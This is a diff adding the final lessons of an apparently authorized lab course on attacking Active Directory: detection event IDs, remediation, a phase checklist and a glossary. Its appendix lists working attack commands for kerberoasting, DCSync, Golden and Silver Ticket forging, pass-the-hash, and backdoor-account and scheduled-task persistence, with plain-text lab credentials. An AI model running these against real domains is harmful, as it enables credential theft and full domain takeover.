+  <h4>The map</h4>
+  <div class="table-wrapper">
+    <table>
+      <thead><tr><th>Attack</th><th>What to watch for</th></tr></thead>
+      <tbody>
+        <tr><td><strong>Kerberoasting</strong></td><td><strong>4769</strong> with RC4 (etype 0x17) service tickets; one user requesting tickets for many SPNs it never uses; requests at odd hours</td></tr>
+        <tr><td><strong>DCSync</strong></td><td><strong>4662</strong> with <code>DS-Replication-Get-Changes</code> / <code>DS-Replication-Get-Changes-All</code> (GUIDs <code>1131f6ad-9c07-11d1-f79f-00c04fc2dcd2</code> / <code>89e95b76-444d-4c62-991a-0facbeda640c</code>) from a host that is not a DC</td></tr>
+        <tr><td><strong>Golden Ticket</strong></td><td><strong>4768/4769</strong> anomalies: nonexistent users, impossible lifetimes (the default forge = 10 years), unusual group combinations in the PAC; TGS activity with <em>no preceding</em> TGT request</td></tr>
+        <tr><td><strong>Silver Ticket</strong></td><td>Service access with <strong>no</strong> 4768/4769 at all (no KDC contact!); 4624 type 3 logons with odd or nonexistent usernames</td></tr>
+        <tr><td><strong>Account creation</strong></td><td><strong>4720</strong> (user created) + <strong>4728/4732</strong> (privileged group change) by a non-admin source</td></tr>
+        <tr><td><strong>Scheduled-task persistence</strong></td><td><strong>4698/4702</strong> (task created/updated) on servers: a new ONSTART SYSTEM task on a DC is near-certain malice</td></tr>
+        <tr><td><strong>Pass-the-Hash</strong></td><td>NTLM logons (4624) where Kerberos is normal; the same account NTLM-authenticating laterally in bursts</td></tr>
+        <tr><td><strong>Log clearing</strong></td><td><strong>1102</strong>: the audit log was cleared. The scrub is louder than the crime</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h4>Writing a detection note</h4>
+  <p>For each attack you ran, your note needs three parts; this is the format SOCs actually use:</p>
+  <ul>
+    <li><strong>Hypothesis:</strong> "An attacker who kerberoasts will generate N service-ticket requests (4769, etype 0x17) from one account in a short window."</li>
+    <li><strong>Query:</strong> the log source and filter that would find it (e.g. <code>EventCode=4769 AND TicketEncryptionType=0x17 | stats count by TargetUserName, ServiceName</code>).</li>
+    <li><strong>Tuning:</strong> what legitimate traffic looks like, so the alert does not cry wolf, and what a true positive looks like in your own captured logs from this lab.</li>
+  </ul>
+  <div class="info-box tip">
+    <div class="info-box-label">You have ground truth</div>
+    <p>Your class just ran these attacks against this exact lab. Your DC's event logs are ground truth; hunt in them. Finding your own Golden Ticket use in 4769 noise is the best detection exercise there is.</p>
+  </div>
+
+  <h4>Journal checkpoint</h4>
+  <p>Pick the three attacks you found most dangerous and write the three-part detection note for each.</p>
+
+  <div class="content-card card-green task-below" id="task-13">
+    <div class="card-title"><svg viewBox="0 0 24 24" fill="currentColor" style="color:var(--color-accent-green-strong)"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z"/></svg><span style="display:inline-block;margin-left:8px;padding:1px 8px;background:var(--color-accent-green-strong);color:#052e16;font-size:0.7rem;font-weight:700;letter-spacing:0.06em;border-radius:4px;vertical-align:middle;">REQUIRED</span>TASK 13: Detection Write-Up</div>
+    <p class="task-file"><strong>Where:</strong> <code>tech journal</code></p>
+    <p><strong>Do:</strong> For three attack steps of your choice (at least one ticket attack and one post-exploitation action), write the hypothesis/query/tuning note. If event logs are available on the DC, run one of your hunts and paste the result.</p>
+    <p><strong>Submit:</strong> Three complete detection notes with event IDs and queries.</p>
+  </div>
+</section>
+
+<section id="lesson-16" class="lesson">
+  <div class="lesson-header">
+    <div class="lesson-number-badge" style="background:linear-gradient(135deg,var(--lesson-2),var(--color-accent-green-strong))">16</div>
+    <div><h2>Mitigations &amp; Remediation</h2><div class="lesson-meta">kill RC4, gMSA, tiering, krbtgt rotation, proving the fix</div></div>
+  </div>
+  <div class="info-box objectives">
+    <div class="info-box-label">In This Lesson</div>
+    <ul>
+      <li>The remediation for every finding in this module, mapped lesson by lesson</li>
+      <li>Why "rotate krbtgt" and "kill RC4" are the two highest-leverage moves</li>
+      <li>The remediation standard of the course: a fix is proven when <em>your</em> exploit fails</li>
+    </ul>
+  </div>
+
+  <h4>The remediation list</h4>
+  <div class="table-wrapper">
+    <table>
+      <thead><tr><th>Finding (lesson)</th><th>Fix</th></tr></thead>
+      <tbody>
+        <tr><td>RC4 kerberoasting (<a href="#lesson-6">Lesson 6</a>)</td><td><strong>Kill RC4</strong>: set <code>SupportedEncryptionTypes</code> to AES-only (the 2025 default). Roasting becomes slow/expensive overnight.</td></tr>
+        <tr><td>Crackable service passwords (<a href="#lesson-6">Lesson 6</a>, <a href="#lesson-7">Lesson 7</a>)</td><td><strong>gMSA</strong> for service accounts: 120-bit random, auto-rotated. Roasting yields nothing usable.</td></tr>
+        <tr><td><code>svc_backup</code> in Domain Admins (<a href="#lesson-5">Lesson 5</a>)</td><td><strong>No SPNs on privileged accounts, ever.</strong> De-privilege service accounts; this single mistake is what turned one crack into full compromise.</td></tr>
+        <tr><td>DA credential spread (<a href="#lesson-8">Lesson 8</a>, <a href="#lesson-13">Lesson 13</a>)</td><td><strong>Tiered administration</strong>, Protected Users group, logon restrictions on privileged accounts; unique local admin passwords (LAPS); reduce NTLM.</td></tr>
+        <tr><td>Golden Ticket persistence (<a href="#lesson-9">Lesson 9</a>)</td><td><strong>krbtgt rotation, twice</strong> after any suspected compromise; monitor for impossible lifetimes (10-year tickets).</td></tr>
+        <tr><td>Silver Ticket persistence (<a href="#lesson-10">Lesson 10</a>)</td><td>Machine/service account password rotation (automatic at scale for machines, gMSA for services).</td></tr>
+        <tr><td>Post-exploitation spread (<a href="#lesson-12">Lesson 12</a>)</td><td>Monitor 4720/4732 by non-admins and 4698 on servers; audit share access; alert on 1102.</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h4>Prove the fix</h4>
+  <p>The course standard: <strong>a fix is only proven when your own exploit fails against it.</strong> After any remediation, re-run the exact attack from your journal and capture the failure. The optional extra-credit task (Task 14, in <a href="#lesson-14">Lesson 14</a>) does exactly this with the krbtgt double reset: re-run the golden-ticket use and watch it die, then document why the second reset was necessary.</p>
+
+  <h4>Journal checkpoint</h4>
+  <p>Write the remediation you would present to this (fictional) client, ordered by risk reduction per unit of effort. Defend your ordering in two sentences.</p>
+</section>
+
+<section id="lesson-17" class="lesson">
+  <div class="lesson-header">
+    <div class="lesson-number-badge" style="background:linear-gradient(135deg,var(--lesson-3),var(--color-accent-purple-strong))">17</div>
+    <div><h2>Field Manual for the Next Domain</h2><div class="lesson-meta">the checklist: this whole module compressed</div></div>
+  </div>
+  <div class="info-box objectives">
+    <div class="info-box-label">In This Lesson</div>
+    <ul>
+      <li>The transferable methodology: what to do on any Windows domain engagement</li>
+      <li>Decision points: which attack when, and how to know you are done</li>
+    </ul>
+  </div>
+  <p>Everything above was one lab. This checklist is the part that transfers: work it top to bottom on any authorized domain engagement. The commands gave you the how; the checklist is the judgment about when to use them.</p>
+
+  <h4>Phase 1: Position (30 min, no exploitation yet)</h4>
+  <ul>
+    <li>&#9744; Confirm foothold, mesh/local IP, and reachability to the DC (88/389/445): <a href="#lesson-1">Lesson 1</a></li>
+    <li>&#9744; Note your identity and privilege level; a domain user is enough to start</li>
+    <li>&#9744; Set up Kerberos config/tooling before you need it under pressure</li>
+  </ul>
+  <h4>Phase 2: Map the domain</h4>
+  <ul>
+    <li>&#9744; DC discovery, domain SID, functional level: <a href="#lesson-5">Lesson 5</a></li>
+    <li>&#9744; Enumerate Domain Admins and privileged groups; look for the account that should not be there</li>
+    <li>&#9744; SPN sweep: which accounts are roastable, and which of those matter (privilege!)?</li>
+  </ul>
+  <h4>Phase 3: Credentials</h4>
+  <ul>
+    <li>&#9744; Kerberoast every interesting SPN; crack offline; map password→account→privilege: <a href="#lesson-6">Lesson 6</a></li>
+    <li>&#9744; If a cracked account is privileged: DCSync immediately: <a href="#lesson-8">Lesson 8</a></li>
+    <li>&#9744; Save every hash; hashes are passwords (PTH) until proven otherwise</li>
+  </ul>
+  <h4>Phase 4: Tickets &amp; persistence</h4>
+  <ul>
+    <li>&#9744; Golden Ticket if you hold <code>krbtgt</code> for breadth; Silver for quiet residency on one service: <a href="#lesson-9">Lesson 9</a></li>
+    <li>&#9744; Persist: one account, one task, the minimum that survives eviction: <a href="#lesson-12">Lesson 12</a></li>
+  </ul>
+  <h4>Phase 5: Objective &amp; exit</h4>
+  <ul>
+    <li>&#9744; Do the thing: loot, proof of impact, business-level damage assessment</li>
+    <li>&#9744; Do <em>not</em> clear logs; it is louder than the intrusion</li>
+    <li>&#9744; Report: chain → evidence → impact → <strong>fix</strong>; hand the blue team your artifact table</li>
+  </ul>
+  <div class="info-box tip">
+    <div class="info-box-label">The one-sentence version</div>
+    <p>Find the account that should not be privileged, turn its password into the domain's keys, forge what the keys sign, and leave with more evidence of your own good hygiene than of their bad luck.</p>
+  </div>
+</section>
+
+
+        <!-- ==== FRAGMENT 6 (appendix + document close) ==== -->
+<section id="appendix" class="lesson">
+  <div class="lesson-header">
+    <div class="lesson-number-badge" style="background:linear-gradient(135deg,var(--lesson-4),#f472b6)">A</div>
+    <div><h2>Appendices: Cheat Sheets &amp; Glossary</h2><div class="lesson-meta">command cheat sheet, troubleshooting, glossary</div></div>
+  </div>
+  <div class="info-box objectives">
+    <div class="info-box-label">In This Lesson</div>
+    <ul>
+      <li>Every command of the module, grouped by phase, with where it runs</li>
+      <li>Symptom → fix troubleshooting for this lab's known quirks</li>
+      <li>Terminology you are expected to own by the end of the course</li>
+    </ul>
+  </div>
+
+  <h4>Appendix A: Command cheat sheet</h4>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[Kali] / [ws08-win11] — see labels per section</span></div>
+    <pre><code># --- position (Kali) ---
+hostname -I; ping -c 2 -W 2 192.168.77.53
+nc -z -v -w 3 192.168.77.53 88   # 389 and 445 too
+# write /tmp/krb5.conf (Lesson 1), then export KRB5_CONFIG=/tmp/krb5.conf
+
+# --- roasting (ws08-win11: Rubeus; or Kali: impacket) ---
+C:\Tools\rubeus.exe kerberoast /domain:ws08.local /dc:192.168.77.53 /creduser:ws08.local\student01 /credpassword:ChamplainWaze! /nowrap
+impacket-GetUserSPNs ws08.local/student01:ChamplainWaze! -dc-ip 192.168.77.53 -request
+
+# --- cracking (Kali) ---
+john --wordlist=/tmp/pass.txt --format=krb5tgs /tmp/tgs.txt
+hashcat -m 13100 -a 0 /tmp/tgs.txt /tmp/pass.txt -D 1        # RC4; 19700 for AES
+
+# --- DCSync (ws08-win11 pivot, exfil via meterpreter) ---
+impacket-secretsdump 'ws08.local/svc_backup:trustno1!@192.168.77.53' &gt; C:\Users\Public\dump.txt
+
+# --- Golden Ticket (Kali, under faketime — see Lesson 9) ---
+faketime '2026-11-19 02:42:00' impacket-ticketer -aesKey &lt;krbtgt AES256&gt; -domain-sid &lt;SID&gt; -domain ws08.local \
+    -user-id 500 -groups 512 Administrator
+faketime '2026-11-19 02:42:00' impacket-describeTicket Administrator.ccache
+export KRB5CCNAME=/tmp/Administrator.ccache
+printf 'use c$\nls\nexit\n' | impacket-smbclient -k -no-pass ws08-dc.ws08.local -target-ip 192.168.77.53
+
+# --- Silver Ticket (Kali, under faketime) ---
+faketime '2026-11-19 02:42:00' impacket-ticketer -aesKey &lt;WS08-DC$ AES256&gt; -domain-sid &lt;SID&gt; -domain ws08.local \
+    -spn cifs/ws08-dc.ws08.local -user-id 500 -groups 512 Administrator
+
+# --- Windows side (ws08-win11 desktop) ---
+C:\Tools\mimikatz.exe "kerberos::golden /user:Administrator /domain:ws08.local /sid:&lt;SID&gt; /krbtgt:&lt;hash&gt; /groups:512 /ptt" "exit"
+C:\Tools\rubeus.exe ptt /ticket:C:\Tools\golden.kirbi
+klist
+
+# --- post-exploitation (ws08-win11 desktop) ---
+net user ws08backdoor V1g!lance2026 /add /domain
+net group "Domain Admins" ws08backdoor /add /domain
+schtasks /create /s ws08-dc /tn "WindowsUpdateCheck" /tr "cmd /c ..." /sc ONSTART /ru SYSTEM /f
+
+# --- psexec / PTH (Kali) ---
+impacket-smbexec -hashes :&lt;NTLM&gt; 'ws08.local/svc_backup@192.168.77.53'
+impacket-wmiexec -hashes :&lt;NTLM&gt; 'ws08.local/svc_backup@192.168.77.53'</code></pre>
+  </div>
+
+  <h4>Appendix B: Troubleshooting</h4>
+  <div class="table-wrapper">
+    <table>
+      <thead><tr><th>Symptom</th><th>Cause / fix</th></tr></thead>
+      <tbody>
+        <tr><td><code>KDC_ERR_ETYPE_NOSUPP</code> from <code>GetUserSPNs -request</code></td><td>Tooling/etype quirk of this 2025 KDC. Use the Rubeus roast from the foothold (<a href="#lesson-6">Lesson 6</a>).</td></tr>
+        <tr><td><code>KRB_AP_ERR_SKEW(Clock skew too great)</code></td><td>The DC clock runs at UTC+8. Check it with <code>net time \\ws08-dc</code>, then run every Kerberos command under <code>faketime</code> matching that time — see the LAB-ONLY WORKAROUND box in <a href="#lesson-9">Lesson 9</a>.</td></tr>
+        <tr><td>Golden Ticket rejected with <code>KDC_ERR_ETYPE_NOSUPP</code></td><td>This KDC only accepts AES. Forge with <code>-aesKey</code> (etype 18), not <code>-nthash</code> (RC4). See <a href="#lesson-9">Lesson 9</a>.</td></tr>
+        <tr><td>Silver Ticket forged but use fails with <code>STATUS_MORE_PROCESSING_REQUIRED</code></td><td>Known impacket/Kerberos session-key quirk for AES256 silvers on this KDC. The forge + <code>describeTicket</code> is the evidence; the Golden Ticket (a TGT) does not hit this. See <a href="#lesson-10">Lesson 10</a>.</td></tr>
+        <tr><td>DCSync fails from the Win11 foothold</td><td>Workstation SYSTEM / <code>WS-08-WIN11$</code> has no replication rights (<code>GetNCChanges: 0x000020f7</code>). Use a Domain Admin credential (<code>svc_backup</code>), not workstation SYSTEM. See <a href="#lesson-8">Lesson 8</a>.</td></tr>
+        <tr><td>impacket target <code>WS08-DC$@192.168.77.53</code> fails name resolution</td><td>The <code>$</code>/<code>@</code> parse ambiguously. Use the user form: <code>svc_backup@192.168.77.53</code> or <code>Administrator@192.168.77.53</code>.</td></tr>
+        <tr><td><code>STATUS_MORE_PROCESSING_REQUIRED</code> from impacket <code>changepasswd</code>/<code>addcomputer</code></td><td>Kerberos handshake quirk on this KDC. Use native <code>net user</code> on the desktop or Metasploit psexec.</td></tr>
+        <tr><td>mimikatz hangs / no output</td><td>Non-interactive console (WinRM). Run interactively on the ws08-win11 desktop.</td></tr>
+        <tr><td>meterpreter <code>execute</code> fails / extensions won't load on the DC</td><td>Nested-virt staging quirk of this lab. Use interactive <code>shell</code> in the session.</td></tr>
+        <tr><td>Ticket rejected: <code>KRB_AP_ERR_MODIFIED</code></td><td>Wrong <code>krbtgt</code>/machine hash or SID mismatch. Re-check the DCSync dump line and the <code>-domain-sid</code> value.</td></tr>
+        <tr><td>"KDC cannot accommodate etype" when using a forged ticket</td><td>RC4 ticket at a hardened KDC. Forge the AES256 variant (<a href="#lesson-9">Lesson 9</a>).</td></tr>
+        <tr><td><code>Clock skew too great</code></td><td>Kerberos allows ~±5 minutes. Check time on Kali vs the DC.</td></tr>
+        <tr><td>Golden ticket stops working after cleanup</td><td>Expected after the krbtgt double reset; that is the final exercise proving the cure.</td></tr>
+        <tr><td>Host SSH / mesh flaky under connection bursts</td><td>Lab infrastructure rate-limiting (README §7). Retry; prefer the Kali mesh path.</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h4>Appendix C: Glossary</h4>
+  <div class="table-wrapper">
+    <table>
+      <thead><tr><th>Term</th><th>Definition</th></tr></thead>
+      <tbody>
+        <tr><td><strong>KDC</strong></td><td>Key Distribution Center: the Kerberos service on a domain controller; combines the AS and TGS roles.</td></tr>
+        <tr><td><strong>AS / TGS</strong></td><td>Authentication Service (verifies you, issues the TGT) / Ticket Granting Service (issues service tickets).</td></tr>
+        <tr><td><strong>TGT</strong></td><td>Ticket Granting Ticket: the "visitor badge" signed with the krbtgt key, presented to request service tickets.</td></tr>
+        <tr><td><strong>Service ticket (TGS)</strong></td><td>A ticket for exactly one SPN, encrypted with the service account's key (<a href="#lesson-2">Lesson 2</a>).</td></tr>
+        <tr><td><strong>PAC</strong></td><td>Privilege Attribute Certificate: the blob in a ticket claiming your identity: user RID, groups. Trusted because the KDC signed it.</td></tr>
+        <tr><td><strong>krbtgt</strong></td><td>The account whose key signs TGTs. Its key is the domain's root of trust; steal it and you can forge any identity (<a href="#lesson-9">Lesson 9</a>).</td></tr>
+        <tr><td><strong>SPN</strong></td><td>Service Principal Name: "this service runs as that account". Determines whose key encrypts the service ticket.</td></tr>
+        <tr><td><strong>RC4 / etype 23</strong></td><td>Legacy Kerberos encryption whose key is MD4 of the password (the NT hash), cheap to brute force. <code>$krb5tgs$23$</code>.</td></tr>
+        <tr><td><strong>AES256 / etype 18</strong></td><td>Modern Kerberos encryption, PBKDF2-derived, slow to crack. <code>$krb5tgs$18$</code>, hashcat 19700.</td></tr>
+        <tr><td><strong>Kerberoasting</strong></td><td>Requesting service tickets for their own sake to capture crackable ciphertext (<a href="#lesson-6">Lesson 6</a>). T1558.003.</td></tr>
+        <tr><td><strong>DCSync</strong></td><td>Abusing directory replication rights to pull every account's keys over the network (<a href="#lesson-8">Lesson 8</a>). T1003.006.</td></tr>
+        <tr><td><strong>Golden Ticket</strong></td><td>A forged TGT with a self-written PAC, signed with the krbgt key (<a href="#lesson-9">Lesson 9</a>). T1558.001.</td></tr>
+        <tr><td><strong>Silver Ticket</strong></td><td>A forged service ticket signed with a service/machine key; no KDC contact (<a href="#lesson-10">Lesson 10</a>). T1558.002.</td></tr>
+        <tr><td><strong>Pass-the-Hash</strong></td><td>Using a dumped NT hash directly as a credential over NTLM/RC4 (<a href="#lesson-13">Lesson 13</a>). T1550.002.</td></tr>
+        <tr><td><strong>Pass-the-Ticket</strong></td><td>Injecting a (forged) ticket into a live session so all its network actions use it (<a href="#lesson-11">Lesson 11</a>).</td></tr>
+        <tr><td><strong>gMSA</strong></td><td>Group Managed Service Account: 120-bit random auto-rotated password; the fix for roasting.</td></tr>
+        <tr><td><strong>RID</strong></td><td>Relative Identifier: the account's unique number inside a domain SID. 500 = Administrator, 502 = krbtgt.</td></tr>
+        <tr><td><strong>NT hash / NTLM</strong></td><td>MD4 of the password. The NT hash <em>is</em> the credential for NTLM and the RC4 Kerberos key: a hash is a password.</td></tr>
+        <tr><td><strong>ccache / kirbi</strong></td><td>Ticket cache file formats (Linux MIT / Windows mimikatz). <code>KRB5CCNAME</code> points Kerberos tools at a ccache.</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+</section>
+
+    </main>
+
+    <aside class="task-rail" id="taskRail" aria-label="Current task">
+        <div class="rail-header">Your Task</div>
+        <div class="rail-phase" id="railPhase">Rules of Engagement &amp; Lab Access</div>
+        <div class="rail-files" id="railFiles"></div>
+        <ul class="rail-actions" id="railActions"></ul>
+        <div class="rail-hint" id="railHint">Green dashed TASK cards in each lesson mark these handoff points.</div>
+    </aside>
+
+    <button class="back-to-top" id="backToTop" aria-label="Back to top" onclick="window.scrollTo({top:0,behavior:'smooth'})">
+        <svg viewBox="0 0 24 24"><path d="M7.41 15.41L12 10.83l4.59 4.58L18 14l-6-6-6 6z"></path></svg>
+    </button>
+
+    <script>
+        function toggleTheme() {
+            const html = document.documentElement;
+            const current = html.getAttribute('data-theme');
+            const next = current === 'dark' ? 'light' : 'dark';
+            html.setAttribute('data-theme', next);
+            localStorage.setItem('sec335-theme', next);
+        }
+        (function() {
+            const saved = localStorage.getItem('sec335-theme');
+            document.documentElement.setAttribute('data-theme', saved || 'dark');
+        })();
+
+        function toggleSidebar() {
+            document.getElementById('sidebar').classList.toggle('open');
+        }
+
+        window.addEventListener('scroll', function() {
+            const scrollTop = window.pageYOffset || document.documentElement.scrollTop;
+            const docHeight = document.documentElement.scrollHeight - document.documentElement.clientHeight;
+            const progress = docHeight > 0 ? (scrollTop / docHeight) * 100 : 0;
+            document.getElementById('progressFill').style.width = progress + '%';
+            const backToTop = document.getElementById('backToTop');
+            if (scrollTop > 400) backToTop.classList.add('visible');
+            else backToTop.classList.remove('visible');
+        });
+
+        (function() {
+            const links = document.querySelectorAll('.sidebar-link');
+            const lessons = document.querySelectorAll('.lesson, .references');
+            function updateActive() {
+                let current = '';
+                lessons.forEach(function(section) {
+                    const rect = section.getBoundingClientRect();
+                    if (rect.top <= 120) current = section.id;
+                });
+                links.forEach(function(link) {
+                    link.classList.remove('active');
+                    if (link.getAttribute('href') === '#' + current) link.classList.add('active');
+                });
+            }
+            window.addEventListener('scroll', updateActive);
+            updateActive();
+        })();
+
+        (function() {
+            const railData = {
+                'lesson-1': {
+                    title: "Rules of Engagement & Lab Access",
+                    files: ["tech journal", "Kali terminal", "ws08-win11 desktop"],
+                    actions: ["Read the rules of engagement and scope", "Log into Kali and RDP to ws08-win11", "Run the position checks and read the port probes", "Sketch the three-machine map"],
+                    hint: "Every later step assumes /tmp/krb5.conf exists — the position check is not optional."
+                },
+                'lesson-2': {
+                    title: "Kerberos in Five Minutes",
+                    files: ["tech journal"],
+                    actions: ["Learn the cast: KDC, krbtgt, SPN, PAC", "Draw the three-step dance", "Compare RC4 vs AES cracking cost", "Copy the attack map table"],
+                    hint: "If you can say who signs what, every attack below becomes obvious."
+                },
+                'lesson-3': {
+                    title: "The Methodology: Attacking a Domain",
+                    files: ["tech journal"],
+                    actions: ["Memorize the kill chain order", "Map each phase to its ATT&CK ID", "Internalize the loop: map → flaw → exploit → explain → fix", "Read the field notes / quirks"],
+                    hint: "The flaw in this lab is an account, not a tool. Find flaws before reaching for tools."
+                },
+                'lesson-4': {
+                    title: "Initial Access: RAT → Kali C2",
+                    files: ["msfvenom", "msfconsole", "ws08-win11"],
+                    actions: ["Confirm the workstation can reach Kali", "Build the reverse payload", "Run the handler and deliver the payload", "Note the callback four-tuple"],
+                    hint: "Reverse connections are the whole trick: outbound traffic, no inbound hole."
+                },
+                'lesson-5': {
+                    title: "Recon from the Foothold",
+                    files: ["ws08-win11 foothold shell"],
+                    actions: ["Identify yourself and the DC", "List Domain Admins", "Sweep SPNs over LDAP", "Spot the planted mistake"],
+                    hint: "The answer is in the Domain Admins listing. Screenshot it before moving on."
+                },
+                'lesson-6': {
+                    title: "Kerberoasting",
+                    files: ["C:\\Tools\\rubeus.exe", "impacket-GetUserSPNs", "/tmp/tgs.txt"],
+                    actions: ["Roast with Rubeus from the foothold", "Or try impacket from Kali", "Save the hashes to /tmp/tgs.txt", "Annotate one hash field by field"],
+                    hint: "KDC_ERR_ETYPE_NOSUPP? Switch to Rubeus — tooling quirk, not technique."
+                },
+                'lesson-7': {
+                    title: "Cracking the Hashes",
+                    files: ["john", "hashcat", "/tmp/pass.txt"],
+                    actions: ["Crack with john (--format=krb5tgs)", "Compare with hashcat -m 13100", "Map password → account → SPN", "Note which hashes resist"],
+                    hint: "Watch for 0 left — completeness is part of the evidence."
+                },
+                'lesson-8': {
+                    title: "DCSync: The Keys to the Kingdom",
+                    files: ["impacket-secretsdump", "/tmp/dump.txt", "meterpreter download"],
+                    actions: ["Dump with secretsdump from the ws08-win11 pivot", "Pull the dump to Kali over the C2 channel", "Isolate the krbtgt lines (RID 502)", "Isolate WS08-DC$ machine keys"],
+                    hint: "The dump file feeds lessons 9, 10 and 13. Keep it safe."
+                },
+                'lesson-9': {
+                    title: "Golden Ticket ★",
+                    files: ["impacket-ticketer", "impacket-describeTicket", "impacket-smbclient"],
+                    actions: ["Obtain the domain SID (lookupsid)", "Forge the AES256 ticket (RC4 is rejected here)", "Inspect the forged PAC with describeTicket", "List the DC's C$ with -k -no-pass"],
+                    hint: "Run Kerberos commands under faketime matching the DC clock — see the clock-skew box."
+                },
+                'lesson-10': {
+                    title: "Silver Ticket",
+                    files: ["impacket-ticketer", "impacket-describeTicket"],
+                    actions: ["Extract the WS08-DC$ machine key", "Forge the cifs/... silver", "Confirm with describeTicket (the evidence)", "Write your golden-vs-silver comparison"],
+                    hint: "No 4768, no 4769, nothing — that absence is the whole point. SMB use of the AES silver hits a known quirk."
+                },
+                'lesson-11': {
+                    title: "Windows-Side Ticket Ops",
+                    files: ["C:\\Tools\\mimikatz.exe", "C:\\Tools\\rubeus.exe", "desktop session"],
+                    actions: ["Forge + /ptt on the ws08-win11 desktop", "Verify with klist", "Write golden.txt to the DC's C$", "Note the forensic artifact in the cache"],
+                    hint: "Interactive desktop only — mimikatz hangs under WinRM on this lab."
+                },
+                'lesson-12': {
+                    title: "Post-Exploitation: The Checklist",
+                    files: ["ws08-win11 desktop", "actor.bat"],
+                    actions: ["Backdoor account + Domain Admins", "DC scheduled task", "One loot-hunt action", "Build your action → artifact table"],
+                    hint: "Do NOT clear the Security log on the shared DC — demonstrate the command on paper only."
+                },
+                'lesson-13': {
+                    title: "psexec & Pass-the-Hash",
+                    files: ["msfconsole", "impacket-smbexec"],
+                    actions: ["Open a session with the DA password", "Open a session with only the NT hash", "Compare the two sessions", "Explain why the hash is a password"],
+                    hint: "Same actions, two auth paths — the difference is the finding."
+                },
+                'lesson-14': {
+                    title: "The Full Attack Chain",
+                    files: ["tech journal"],
+                    actions: ["Write the chain as finding → evidence → impact", "Draft the board-level impact statement", "Coordinate the krbtgt double reset", "Watch the golden ticket die"],
+                    hint: "The failing-ticket screenshot after the double reset is the money shot."
+                },
+                'lesson-15': {
+                    title: "Detection: The Blue Team View",
+                    files: ["tech journal", "DC event logs"],
+                    actions: ["Match every attack to its event ID", "Write 3 hypothesis/query/tuning notes", "Hunt for your own activity in the logs", "Tune one query against false positives"],
+                    hint: "You have ground truth: your own attack traffic. Hunt it."
+                },
+                'lesson-16': {
+                    title: "Mitigations & Remediation",
+                    files: ["tech journal"],
+                    actions: ["Map each finding to its fix", "Prioritize: risk reduction per effort", "Note which fixes break which attack", "Plan a prove-the-fix retest"],
+                    hint: "A fix is only proven when your own exploit fails against it."
+                },
+                'lesson-17': {
+                    title: "Field Manual for the Next Domain",
+                    files: ["checklist"],
+                    actions: ["Walk the five phases", "Mark what you would do differently", "Keep the one-sentence version", "Use this on the assessment"],
+                    hint: "This checklist is the module compressed — it is what transfers."
+                },
+                'appendix': {
+                    title: "Appendices: Cheat Sheets & Glossary",
+                    files: ["cheat sheet", "troubleshooting", "glossary"],
+                    actions: ["Grab the command for your phase", "Match your symptom in troubleshooting", "Own the glossary terms"],
+                    hint: "Appendix B has the fix for every quirk you may hit in class."
+                }
+            };
+            function setRail(id) {
+                const d = railData[id];
+                if (!d) return;
+                document.getElementById('railPhase').textContent = d.title;
+                const filesEl = document.getElementById('railFiles');
+                if (d.files && d.files.length) {
+                    filesEl.innerHTML = d.files.map(function(f) {
+                        return '<span class="rail-file">' + f + '</span>';
+                    }).join('');
+                } else {
+                    filesEl.innerHTML = '<span class="rail-file muted">No files</span>';
+                }
+                document.getElementById('railActions').innerHTML = d.actions.map(function(a) {
+                    return '<li>' + a + '</li>';
+                }).join('');
+                document.getElementById('railHint').textContent = d.hint || '';
+            }
+            const railSections = document.querySelectorAll('.lesson, .references');
+            if ('IntersectionObserver' in window) {
+                const railObs = new IntersectionObserver(function(entries) {
+                    entries.forEach(function(entry) {
+                        if (entry.isIntersecting) setRail(entry.target.id);
+                    });
+                }, { rootMargin: '-20% 0px -50% 0px' });
+                railSections.forEach(function(s) { railObs.observe(s); });
+            }
+            setRail('lesson-1');
+        })();
+
+        document.querySelectorAll('.sidebar-link').forEach(function(link) {
+            link.addEventListener('click', function() {
+                if (window.innerWidth <= 768) {
+                    document.getElementById('sidebar').classList.remove('open');
+                }
+            });
+        });
+
+        document.querySelector('.theme-toggle').addEventListener('keydown', function(e) {
+            if (e.key === 'Enter' || e.key === ' ') {
+                e.preventDefault();
+                toggleTheme();
+            }
+        });
+    </script>
+</body>
+</html>
